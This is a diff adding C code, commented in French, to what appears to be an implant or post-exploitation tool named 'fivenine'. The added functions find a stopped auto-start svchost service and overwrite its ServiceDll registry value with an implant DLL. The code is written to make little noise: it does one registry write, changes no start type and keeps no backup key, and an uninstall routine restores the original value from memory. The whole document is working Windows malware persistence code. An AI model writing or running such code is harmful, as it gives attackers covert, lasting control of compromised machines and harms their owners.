@@ -114,6 +114,166 @@ int fivenine_is_installed(void)
 }
 
 /* ==========================================================
+ * PERSISTANCE SERVICE MINIMALE (SVC_PERSIST_MIN) — faible bruit
+ * ========================================================== */
+
+/* définie plus bas (section ServiceDll hijack) */
+static int svc_read_servicedll(const char *svc_name, char *dll_out, size_t dll_len,
+                               DWORD *type_out);
+
+/* État original gardé EN MÉMOIRE (pas de backup registre séparé). */
+static char  g_min_svc_name[256];
+static char  g_min_orig_dll[MAX_PATH];
+static DWORD g_min_orig_dll_type = REG_EXPAND_SZ;
+
+/* Comme svc_write_servicedll mais restaure le type registre d'origine. */
+static int svc_write_servicedll_typed(const char *svc_name, const char *dll_path,
+                                      DWORD reg_type) {
+    char subkey[512];
+    snprintf(subkey, sizeof(subkey),
+             "SYSTEM\\CurrentControlSet\\Services\\%s\\Parameters", svc_name);
+
+    HKEY hk;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_SET_VALUE, &hk)
+        != ERROR_SUCCESS)
+        return -1;
+
+    LONG rc = RegSetValueExA(hk, "ServiceDll", 0, reg_type,
+                             (const BYTE *)dll_path,
+                             (DWORD)(strlen(dll_path) + 1));
+    RegCloseKey(hk);
+    return (rc == ERROR_SUCCESS) ? 0 : -1;
+}
+
+/* Candidat MINIMAL : svchost arrêté, non désactivé, hors blocklist,
+ * DÉJÀ SERVICE_AUTO_START, avec ServiceDll. */
+static int svc_find_candidate_min(SC_HANDLE scm, char *name_out, size_t name_len,
+                                  char *dll_out, size_t dll_len,
+                                  DWORD *dll_type_out) {
+    DWORD needed = 0, returned = 0;
+    EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
+                          SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
+                          SERVICE_STATE_ALL, NULL, 0, &needed, &returned,
+                          NULL, NULL);
+    if (needed == 0) return -1;
+
+    ENUM_SERVICE_STATUS_PROCESSA *svcs =
+        (ENUM_SERVICE_STATUS_PROCESSA *)malloc(needed);
+    if (!svcs) return -1;
+
+    if (!EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
+                               SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
+                               SERVICE_STATE_ALL, (LPBYTE)svcs, needed, &needed,
+                               &returned, NULL, NULL)) {
+        free(svcs);
+        return -1;
+    }
+
+    int found = -1;
+    for (DWORD i = 0; i < returned; i++) {
+        const char *name = svcs[i].lpServiceName;
+        if (svcs[i].ServiceStatusProcess.dwCurrentState != SERVICE_STOPPED)
+            continue;
+        if (svc_is_blocked(name))
+            continue;
+
+        SC_HANDLE svc = OpenServiceA(scm, name, SERVICE_QUERY_CONFIG);
+        if (!svc) continue;
+
+        QUERY_SERVICE_CONFIGA *cfg = NULL;
+        DWORD cfg_needed = 0;
+        QueryServiceConfigA(svc, NULL, 0, &cfg_needed);
+        if (cfg_needed > 0) {
+            cfg = (QUERY_SERVICE_CONFIGA *)malloc(cfg_needed);
+            if (cfg && QueryServiceConfigA(svc, cfg, cfg_needed, &cfg_needed)) {
+                if (cfg->dwStartType == SERVICE_AUTO_START &&       /* déjà auto */
+                    cfg->dwStartType != SERVICE_DISABLED &&
+                    cfg->lpBinaryPathName &&
+                    strstr(cfg->lpBinaryPathName, "svchost.exe") != NULL) {
+                    if (svc_read_servicedll(name, dll_out, dll_len,
+                                            dll_type_out) == 0) {
+                        strncpy(name_out, name, name_len - 1);
+                        name_out[name_len - 1] = '\0';
+                        found = 0;
+                    }
+                }
+            }
+            free(cfg);
+        }
+        CloseServiceHandle(svc);
+        if (found == 0) break;
+    }
+    free(svcs);
+    return found;
+}
+
+int fivenine_min_svc_install(const char *dll_path, char *info_out, size_t info_len) {
+    if (!dll_path || !dll_path[0]) return FSVC_MIN_ERR_MODIFY;
+    if (!IsUserAnAdmin()) {
+        snprintf(info_out, info_len, "prerequis: admin/SYSTEM deja present requis (pas runas)");
+        return FSVC_MIN_ERR_NOT_ADMIN;
+    }
+
+    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_ENUMERATE_SERVICE);
+    if (!scm) {
+        snprintf(info_out, info_len, "OpenSCManager a echoue (err=%lu)", GetLastError());
+        return FSVC_MIN_ERR_NO_SCM;
+    }
+
+    char svc_name[256] = {0};
+    char orig_dll[MAX_PATH] = {0};
+    DWORD orig_dll_type = REG_EXPAND_SZ;
+
+    if (svc_find_candidate_min(scm, svc_name, sizeof(svc_name),
+                               orig_dll, sizeof(orig_dll), &orig_dll_type) != 0) {
+        CloseServiceHandle(scm);
+        snprintf(info_out, info_len,
+                 "aucun service svchost eligible (arrete + AUTO_START + ServiceDll) trouve");
+        return FSVC_MIN_ERR_NO_CANDIDAT;
+    }
+
+    /* UNE seule ecriture : ServiceDll. Pas de changement de type demarrage. */
+    if (svc_write_servicedll_typed(svc_name, dll_path, REG_EXPAND_SZ) != 0) {
+        CloseServiceHandle(scm);
+        snprintf(info_out, info_len, "remplacement ServiceDll impossible (err=%lu)", GetLastError());
+        return FSVC_MIN_ERR_MODIFY;
+    }
+
+    /* sauvegarde EN MEMOIRE (pas de cle registre backup) pour SVC_UNPERSIST_MIN */
+    strncpy(g_min_svc_name, svc_name, sizeof(g_min_svc_name) - 1);
+    g_min_svc_name[sizeof(g_min_svc_name) - 1] = '\0';
+    strncpy(g_min_orig_dll, orig_dll, sizeof(g_min_orig_dll) - 1);
+    g_min_orig_dll[sizeof(g_min_orig_dll) - 1] = '\0';
+    g_min_orig_dll_type = orig_dll_type;
+
+    CloseServiceHandle(scm);
+    snprintf(info_out, info_len,
+             "svc=%s ServiceDll->implant (1 ecriture, deja AUTO_START, pas runas/schtasks/backup/restart)",
+             svc_name);
+    return 0;
+}
+
+int fivenine_min_svc_uninstall(char *info_out, size_t info_len) {
+    if (!IsUserAnAdmin()) {
+        snprintf(info_out, info_len, "prerequis: admin/SYSTEM deja present requis (pas runas)");
+        return FSVC_MIN_ERR_NOT_ADMIN;
+    }
+    if (!g_min_svc_name[0] || !g_min_orig_dll[0]) {
+        snprintf(info_out, info_len,
+                 "pas d'etat original en memoire (session autre ?) -> snapshot restauration manuelle");
+        return FSVC_MIN_ERR_NO_STATE;
+    }
+
+    int rc = svc_write_servicedll_typed(g_min_svc_name, g_min_orig_dll,
+                                        g_min_orig_dll_type);
+    snprintf(info_out, info_len, "svc=%s ServiceDll restaure (%s)",
+             g_min_svc_name, rc == 0 ? "ok" : "echec");
+    g_min_svc_name[0] = '\0';
+    g_min_orig_dll[0] = '\0';
+    return rc == 0 ? 0 : FSVC_MIN_ERR_MODIFY;
+}
+
+/* ==========================================================
  * PERSISTANCE PAR SERVICE EXISTANT (ServiceDll hijack, svchost)
  * ========================================================== */
 
